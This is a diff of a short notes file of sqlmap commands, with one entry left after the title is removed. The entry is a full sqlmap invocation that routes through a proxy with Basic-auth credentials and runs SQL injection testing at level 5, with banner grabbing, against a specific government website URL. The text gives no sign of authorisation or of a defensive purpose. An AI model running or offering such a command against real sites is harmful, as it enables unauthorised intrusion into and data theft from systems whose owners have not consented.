@@ -1,5 +1,3 @@
-# SQLMAP commands
-
 ### Access through proxy with user credentials
 ```
 psj@ubuntu:~/Downloads/sqlmap_project$ python sqlmap.py --proxy="http://192.168.2.1:8080" --auth-type=Basic --auth-cred=xxx:xxx -u http://www.amd.gov.in/app16/ -b --time-sec=15 --level=5
